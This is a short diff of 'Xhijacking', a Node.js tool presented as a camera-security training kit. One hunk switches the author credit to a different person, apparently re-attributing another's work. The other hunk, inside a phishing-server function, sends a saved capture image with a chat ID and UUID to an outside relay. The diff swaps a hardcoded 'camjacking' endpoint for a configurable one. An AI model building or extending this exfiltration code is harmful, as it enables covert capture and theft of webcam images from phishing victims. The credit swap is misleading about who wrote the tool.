@@ -3,7 +3,7 @@
  * Xhijacking - Camera Awareness & Security Training Toolkit (CLI)
  * ---------------------------------------------------------------
  *
- * Author      : Karthikeyan (https://karthithehacker.com)
+ * Author      : M. Hajmal Irfan (https://github.com/hajmalirfan)
  * GitHub      : https://github.com/hajmalirfan/XHIJACKING
  * Project     : xhijacking - A CLI framework for camera security awareness, phishing simulation, and cybersecurity training labs.
  *
@@ -102,7 +102,7 @@ function phishingServer(name,publicUrl,temp,servePath, port = 8080,rl,onReturnTo
       console.log(`[+] Log Timestamp: ${RED}${new Date(timestamp).toISOString()}${RESET}`);
       console.log(`[+] Saved file: ${RED}${filePath}${RESET}`);
       const response = await sendToPhp({
-            endpoint: " https://api.cappriciosec.com/Telegram/camjackingv2.php",   
+            endpoint: process.env.TELEGRAM_RELAY_URL || "",
             imagePath: filePath,
             chatid: chatid,
             uuid: userUUID,
